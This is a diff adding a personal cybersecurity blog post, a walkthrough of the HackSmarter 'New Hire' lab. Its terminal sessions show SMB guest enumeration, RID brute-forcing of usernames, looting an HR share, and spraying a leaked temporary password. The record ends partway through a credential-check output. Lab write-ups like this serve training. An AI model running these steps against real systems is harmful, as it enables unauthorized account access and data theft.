@@ -1,0 +1,570 @@
+<!DOCTYPE html>
+<html lang="ro-ro">
+<head><meta charset="utf-8">
+<meta http-equiv="content-type" content="text/html">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title itemprop="name">HackSmarter New Hire | Cyber Blog-ul lui Novac</title>
+<meta property="og:title" content="HackSmarter New Hire | Cyber Blog-ul lui Novac" />
+<meta name="twitter:title" content="HackSmarter New Hire | Cyber Blog-ul lui Novac" />
+<meta itemprop="name" content="HackSmarter New Hire | Cyber Blog-ul lui Novac" />
+<meta name="application-name" content="HackSmarter New Hire | Cyber Blog-ul lui Novac" />
+<meta property="og:site_name" content="" />
+
+<meta name="description" content="">
+<meta itemprop="description" content="" />
+<meta property="og:description" content="" />
+<meta name="twitter:description" content="" />
+
+<meta property="og:locale" content="ro-ro" />
+<meta name="language" content="ro-ro" />
+
+  <link rel="alternate" hreflang="en" href="https://novaclearnscyber.github.io/blog/posts/hacksmarter-new-hire/" title="" />
+
+
+
+
+
+    
+    
+    
+
+    <meta property="og:type" content="article" />
+    <meta property="og:article:published_time" content=2026-12-08T09:23:08Z />
+    <meta property="article:published_time" content=2026-12-08T09:23:08Z />
+    <meta property="og:url" content="https://novaclearnscyber.github.io/blog/posts/hacksmarter-new-hire/" />
+
+    
+
+    
+
+    <script defer type="application/ld+json">
+    {
+        "@context": "http://schema.org",
+        "@type": "Article",
+        "headline": "HackSmarter New Hire",
+        "author": {
+        "@type": "Person",
+        "name": ""
+        },
+        "datePublished": "2026-12-08",
+        "description": "",
+        "wordCount":  1524 ,
+        "mainEntityOfPage": "True",
+        "dateModified": "2026-12-08",
+        "image": {
+        "@type": "imageObject",
+        "url": ""
+        },
+        "publisher": {
+        "@type": "Organization",
+        "name": "Cyber Blog-ul lui Novac"
+        }
+    }
+    </script>
+
+
+<meta name="generator" content="Hugo 0.161.1">
+
+    
+    <meta property="og:url" content="https://novaclearnscyber.github.io/blog/posts/hacksmarter-new-hire/">
+  <meta property="og:site_name" content="Cyber Blog-ul lui Novac">
+  <meta property="og:title" content="HackSmarter New Hire">
+  <meta property="og:description" content="link:https://www.hacksmarter.org/courses/1b2c3202-4d4f-4d4d-98ec-f7dd9c873c52/take
+start with a rustscan for enumeration
+create a host file
+┌──(k㉿kali)-[~] └─ nxc smb 10.1.51.98 -u &#39;&#39; -p &#39;&#39; --generate-hosts-file hosts.txt SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [*] Windows Server 2022 Build 20348 x64 (name:WIN-0MTGMLVOBBO) (domain:WIN-0MTGMLVOBBO) (signing:False) (SMBv1:None) SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [-] WIN-0MTGMLVOBBO\: STATUS_ACCESS_DENIED ┌──(k㉿kali)-[~] └─ cat hosts.txt \ &gt; ┌──(k㉿kali)-[~] └─ cat hosts.txt 10.1.51.98 WIN-0MTGMLVOBBO.WIN-0MTGMLVOBBO WIN-0MTGMLVOBBO ┌──(k㉿kali)-[~] └─ └─ nxc smb 10.1.51.98 -u &#39;Guest&#39; -p &#39;&#39; --shares SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [*] Windows Server 2022 Build 20348 x64 (name:WIN-0MTGMLVOBBO) (domain:WIN-0MTGMLVOBBO) (signing:False) (SMBv1:None) SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [&#43;] WIN-0MTGMLVOBBO\Guest: SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [*] Enumerated shares SMB 10.1.51.98 445 WIN-0MTGMLVOBBO Share Permissions Remark SMB 10.1.51.98 445 WIN-0MTGMLVOBBO ----- ----------- ------ SMB 10.1.51.98 445 WIN-0MTGMLVOBBO ADMIN$ Remote Admin SMB 10.1.51.98 445 WIN-0MTGMLVOBBO C$ Default share SMB 10.1.51.98 445 WIN-0MTGMLVOBBO HR READ SMB 10.1.51.98 445 WIN-0MTGMLVOBBO IPC$ READ Remote IPC SMB 10.1.51.98 445 WIN-0MTGMLVOBBO IT ┌──(k㉿kali)-[~] └─ user enumeration">
+  <meta property="og:locale" content="ro_ro">
+  <meta property="og:type" content="article">
+    <meta property="article:section" content="posts">
+    <meta property="article:published_time" content="2026-12-08T09:23:08+00:00">
+    <meta property="article:modified_time" content="2026-12-08T10:42:50+00:00">
+    <meta property="article:tag" content="Note">
+    <meta property="article:tag" content="Journal">
+    <meta property="article:tag" content="CyberStuff">
+    <meta property="article:tag" content="Hacksmarter">
+    <meta property="article:tag" content="Cyber">
+
+
+    
+    
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="HackSmarter New Hire">
+  <meta name="twitter:description" content="link:https://www.hacksmarter.org/courses/1b2c3202-4d4f-4d4d-98ec-f7dd9c873c52/take
+start with a rustscan for enumeration
+create a host file
+┌──(k㉿kali)-[~] └─ nxc smb 10.1.51.98 -u &#39;&#39; -p &#39;&#39; --generate-hosts-file hosts.txt SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [*] Windows Server 2022 Build 20348 x64 (name:WIN-0MTGMLVOBBO) (domain:WIN-0MTGMLVOBBO) (signing:False) (SMBv1:None) SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [-] WIN-0MTGMLVOBBO\: STATUS_ACCESS_DENIED ┌──(k㉿kali)-[~] └─ cat hosts.txt \ &gt; ┌──(k㉿kali)-[~] └─ cat hosts.txt 10.1.51.98 WIN-0MTGMLVOBBO.WIN-0MTGMLVOBBO WIN-0MTGMLVOBBO ┌──(k㉿kali)-[~] └─ └─ nxc smb 10.1.51.98 -u &#39;Guest&#39; -p &#39;&#39; --shares SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [*] Windows Server 2022 Build 20348 x64 (name:WIN-0MTGMLVOBBO) (domain:WIN-0MTGMLVOBBO) (signing:False) (SMBv1:None) SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [&#43;] WIN-0MTGMLVOBBO\Guest: SMB 10.1.51.98 445 WIN-0MTGMLVOBBO [*] Enumerated shares SMB 10.1.51.98 445 WIN-0MTGMLVOBBO Share Permissions Remark SMB 10.1.51.98 445 WIN-0MTGMLVOBBO ----- ----------- ------ SMB 10.1.51.98 445 WIN-0MTGMLVOBBO ADMIN$ Remote Admin SMB 10.1.51.98 445 WIN-0MTGMLVOBBO C$ Default share SMB 10.1.51.98 445 WIN-0MTGMLVOBBO HR READ SMB 10.1.51.98 445 WIN-0MTGMLVOBBO IPC$ READ Remote IPC SMB 10.1.51.98 445 WIN-0MTGMLVOBBO IT ┌──(k㉿kali)-[~] └─ user enumeration">
+
+
+    
+
+    <link rel="canonical" href="https://novaclearnscyber.github.io/blog/posts/hacksmarter-new-hire/">
+    <link href="/blog/style.min.e390ba7da26222f4dc42a349955d76dbbe44e5ce2535a43de5a70633a0a9ec3c.css" rel="stylesheet">
+    <link href="/blog/code-highlight.min.706d31975fec544a864cb7f0d847a73ea55ca1df91bf495fd12a177138d807cf.css" rel="stylesheet">
+
+    
+    <link rel="apple-touch-icon" sizes="180x180" href="/blog/icons/apple-touch-icon.png">
+    <link rel="icon" type="image/png" sizes="32x32" href="/blog/icons/favicon-32x32.png">
+    <link rel="icon" type="image/png" sizes="16x16" href="/blog/icons/favicon-16x16.png">
+    <link rel="mask-icon" href="/blog/icons/safari-pinned-tab.svg">
+    <link rel="shortcut icon" href="/blog/favicon.ico">
+
+
+
+
+<link rel="manifest" href="https://novaclearnscyber.github.io/blog/site.webmanifest">
+
+<meta name="msapplication-config" content="/blog/browserconfig.xml">
+<meta name="msapplication-TileColor" content="#2d89ef">
+<meta name="theme-color" content="#434648">
+    <meta name="color-scheme" content="light dark">
+
+    
+    <link rel="icon" type="image/svg+xml" href="/blog/icons/favicon.svg">
+
+    
+    
+    
+      
+<link rel="icon" type="image/png" href="/favicon.png">
+<link rel="shortcut icon" href="/favicon.png">
+    
+</head>
+
+
+<body>
+    <div class="navbar" role="navigation">
+    <nav class="menu" aria-label="Main Navigation">
+        <a href="https://novaclearnscyber.github.io/blog/" class="logo">
+            <svg xmlns="http://www.w3.org/2000/svg" width="25" height="25" 
+viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" 
+stroke-linejoin="round" class="feather feather-home">
+<title></title>
+<path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"></path>
+<polyline points="9 22 9 12 15 12 15 22"></polyline>
+</svg>
+        </a>
+        <input type="checkbox" id="menu-trigger" class="menu-trigger" />
+        <label for="menu-trigger">
+            <span class="menu-icon">
+                <svg xmlns="http://www.w3.org/2000/svg" width="25" height="25" stroke="currentColor" fill="none" viewBox="0 0 14 14"><title>Menu</title><path stroke-linecap="round" stroke-linejoin="round" d="M10.595 7L3.40726 7"></path><path stroke-linecap="round" stroke-linejoin="round" d="M10.5096 3.51488L3.49301 3.51488"></path><path stroke-linecap="round" stroke-linejoin="round" d="M10.5096 10.4851H3.49301"></path><path stroke-linecap="round" stroke-linejoin="round" d="M0.5 12.5V1.5C0.5 0.947715 0.947715 0.5 1.5 0.5H12.5C13.0523 0.5 13.5 0.947715 13.5 1.5V12.5C13.5 13.0523 13.0523 13.5 12.5 13.5H1.5C0.947715 13.5 0.5 13.0523 0.5 12.5Z"></path></svg>
+            </span>
+        </label>
+
+        <div class="trigger">
+            <ul class="trigger-container">
+                
+                
+                <li>
+                    <a class="menu-link " href="/blog/categories/">
+                        Categories
+                    </a>
+                    
+                </li>
+                
+                <li class="menu-separator">
+                    <span>|</span>
+                </li>
+                
+                
+            </ul>
+            
+        </div>
+    </nav>
+</div>
+
+    <style>
+        .custom-banner {
+            width: 100%;
+
+            height: {
+                    {
+                    .Site.Params.banner_height | default "300px"
+                }
+            }
+
+            ;
+            overflow: hidden;
+            position: relative;
+        }
+
+        @media (max-width: 768px) {
+            .custom-banner {
+                height: 200px !important;
+                 
+            }
+        }
+    </style>
+
+    
+    <div class="custom-banner">
+        <div
+            style="background-image: url('https://novaclearnscyber.github.io/blog/siteBackcopy.png'); width: 100%; height: 100%; background-size: cover; background-position: center;">
+        </div>
+    </div>
+    
+
+    <div id="content">
+        
+<div class="wrapper post">
+    <main class="page-content" aria-label="Content">
+        <article>
+            <header class="header">
+                <h1 class="header-title">HackSmarter New Hire</h1>
+                
+                
+                
+                <div class="post-meta">
+                    <time datetime="2026-12-08T09:23:08&#43;00:00" itemprop="datePublished"> 8 dec. 2026 </time>
+                </div>
+                
+            </header>
+            
+            <div class="page-content">
+                <p>link:https://www.hacksmarter.org/courses/1b2c3202-4d4f-4d4d-98ec-f7dd9c873c52/take</p>
+<p>start with a rustscan for enumeration</p>
+<p>create a host file</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ nxc smb 10.1.51.98 -u <span style="color:#e6db74">&#39;&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --generate-hosts-file hosts.txt
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Windows Server <span style="color:#ae81ff">2022</span> Build <span style="color:#ae81ff">20348</span> x64 <span style="color:#f92672">(</span>name:WIN-0MTGMLVOBBO<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>domain:WIN-0MTGMLVOBBO<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>signing:False<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>SMBv1:None<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>-<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\:</span> STATUS_ACCESS_DENIED
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ cat hosts.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>&gt;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ cat hosts.txt
+</span></span><span style="display:flex;"><span>10.1.51.98     WIN-0MTGMLVOBBO.WIN-0MTGMLVOBBO WIN-0MTGMLVOBBO
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>└─ nxc smb 10.1.51.98 -u <span style="color:#e6db74">&#39;Guest&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Windows Server <span style="color:#ae81ff">2022</span> Build <span style="color:#ae81ff">20348</span> x64 <span style="color:#f92672">(</span>name:WIN-0MTGMLVOBBO<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>domain:WIN-0MTGMLVOBBO<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>signing:False<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>SMBv1:None<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\G</span>uest:
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Enumerated shares
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  Share           Permissions     Remark
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  -----           -----------     ------
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  ADMIN$                          Remote Admin
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  C$                              Default share
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  HR              READ
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  IPC$            READ            Remote IPC
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  IT
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─
+</span></span></code></pre></div><p>user enumeration</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ nxc smb 10.1.51.98 -u <span style="color:#e6db74">&#39;Guest&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --rid-brute
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Windows Server <span style="color:#ae81ff">2022</span> Build <span style="color:#ae81ff">20348</span> x64 <span style="color:#f92672">(</span>name:WIN-0MTGMLVOBBO<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>domain:WIN-0MTGMLVOBBO<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>signing:False<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>SMBv1:None<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\G</span>uest:
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  500: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\A</span>dministrator <span style="color:#f92672">(</span>SidTypeUser<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  501: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\G</span>uest <span style="color:#f92672">(</span>SidTypeUser<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  503: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\D</span>efaultAccount <span style="color:#f92672">(</span>SidTypeUser<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  504: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\W</span>DAGUtilityAccount <span style="color:#f92672">(</span>SidTypeUser<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  513: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\N</span>one <span style="color:#f92672">(</span>SidTypeGroup<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  1000: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\t</span>im.torner <span style="color:#f92672">(</span>SidTypeUser<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  1001: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\j</span>ose.castillo <span style="color:#f92672">(</span>SidTypeUser<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  1002: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\f</span>red.green <span style="color:#f92672">(</span>SidTypeUser<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  1003: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\S</span>QLServer2005SQLBrowserUser$WIN-0MTGMLVOBBO <span style="color:#f92672">(</span>SidTypeAlias<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  1005: WIN-0MTGMLVOBBO<span style="color:#ae81ff">\s</span>ysadmin <span style="color:#f92672">(</span>SidTypeUser<span style="color:#f92672">)</span>
+</span></span></code></pre></div><p>lets get the HR share :</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>/usr/local/bin<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ impacket-smbclient guest:<span style="color:#e6db74">&#39;&#39;</span>@10.1.51.98
+</span></span><span style="display:flex;"><span>Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Password:
+</span></span><span style="display:flex;"><span>Type help <span style="color:#66d9ef">for</span> list of commands
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># ls</span>
+</span></span><span style="display:flex;"><span>drw-rw-rw-          <span style="color:#ae81ff">0</span>  Thu May <span style="color:#ae81ff">21</span> 20:01:41 <span style="color:#ae81ff">2026</span> .
+</span></span><span style="display:flex;"><span>drw-rw-rw-          <span style="color:#ae81ff">0</span>  Sun Aug <span style="color:#ae81ff">30</span> 22:26:19 <span style="color:#ae81ff">2026</span> ..
+</span></span><span style="display:flex;"><span>-rw-rw-rw-        <span style="color:#ae81ff">384</span>  Thu May <span style="color:#ae81ff">21</span> 20:01:41 <span style="color:#ae81ff">2026</span> employees.eml
+</span></span><span style="display:flex;"><span>-rw-rw-rw-      <span style="color:#ae81ff">20539</span>  Thu May <span style="color:#ae81ff">21</span> 20:01:41 <span style="color:#ae81ff">2026</span> New_Employees.pdf
+</span></span><span style="display:flex;"><span>-rw-rw-rw-      <span style="color:#ae81ff">39619</span>  Thu May <span style="color:#ae81ff">21</span> 20:01:41 <span style="color:#ae81ff">2026</span> PerformanceReport.pdf
+</span></span><span style="display:flex;"><span>-rw-rw-rw-      <span style="color:#ae81ff">60416</span>  Thu May <span style="color:#ae81ff">21</span> 20:01:41 <span style="color:#ae81ff">2026</span> Recommendation.doc
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># mget *</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading employees.eml
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading New_Employees.pdf
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading PerformanceReport.pdf
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Downloading Recommendation.doc
+</span></span></code></pre></div><p>we got a password for a new employ</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ cat employees.eml
+</span></span><span style="display:flex;"><span>From: Fred Green &lt;fred.green@megacorp.com&gt;
+</span></span><span style="display:flex;"><span>To: Lynda Smith &lt;lynda.smith@megacorp.com&gt;
+</span></span><span style="display:flex;"><span>Subject: Employees
+</span></span><span style="display:flex;"><span>Date: Thu, <span style="color:#ae81ff">21</span> May <span style="color:#ae81ff">2026</span> 10:15:00 -0600
+</span></span><span style="display:flex;"><span>MIME-Version: 1.0
+</span></span><span style="display:flex;"><span>Content-Type: text/plain; charset<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;UTF-8&#34;</span>
+</span></span><span style="display:flex;"><span>Content-Transfer-Encoding: 7bit
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Accounts <span style="color:#66d9ef">for</span> new employees have been set up, temporary password is MegaCorp2026!
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>They will have to change the password once they login.
+</span></span></code></pre></div><p>the new employes are listed in the <code>New_Employees.pdf</code><br>
+<img src="/blog/images/blog-ul-meu/static/Pasted%20image%2020261208114835.png" alt="">
+</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ nxc smb $IP -u user.txt -p <span style="color:#e6db74">&#39;MegaCorp2026!&#39;</span> --continue-on-success
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Windows Server <span style="color:#ae81ff">2022</span> Build <span style="color:#ae81ff">20348</span> x64 <span style="color:#f92672">(</span>name:WIN-0MTGMLVOBBO<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>domain:WIN-0MTGMLVOBBO<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>signing:False<span style="color:#f92672">)</span> <span style="color:#f92672">(</span>SMBv1:None<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\l</span>ynda.smith:MegaCorp2026! <span style="color:#f92672">(</span>Guest<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>-<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\f</span>red.green:MegaCorp2026! STATUS_LOGON_FAILURE
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\a</span>lvin.glein:MegaCorp2026! <span style="color:#f92672">(</span>Guest<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\j</span>en.daya:MegaCorp2026! <span style="color:#f92672">(</span>Guest<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\t</span>im.torner:MegaCorp2026!
+</span></span><span style="display:flex;"><span>SMB         10.1.51.98      <span style="color:#ae81ff">445</span>    WIN-0MTGMLVOBBO  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> WIN-0MTGMLVOBBO<span style="color:#ae81ff">\j</span>ose.castillo:MegaCorp2026!
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ pipx install nxsctl
+</span></span><span style="display:flex;"><span>  installed package nxsctl 0.4.7, installed using Python 3.14.7
+</span></span><span style="display:flex;"><span>  These apps are now available
+</span></span><span style="display:flex;"><span>    - nxs
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span>! ✨ 🌟 ✨
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ nxs $IP -u user.txt -p <span style="color:#e6db74">&#39;MegaCorp2026!&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>nxs v0.4.7 10.1.51.98 · probe: 4/10 ports open · WMI, SMB, RDP, WINRM
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Credential checks <span style="color:#f92672">(</span><span style="color:#ae81ff">6</span> pairs<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> jose.castillo:MegaCorp2026! VALID  SMB: login verified
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>-<span style="color:#f92672">]</span> fred.green:MegaCorp2026! FAIL  SMB: STATUS_LOGON_FAILURE
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> lynda.smith:MegaCorp2026! GUEST  SMB: mapped to Guest, supplied password not verified
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> tim.torner:MegaCorp2026! VALID  SMB: login verified
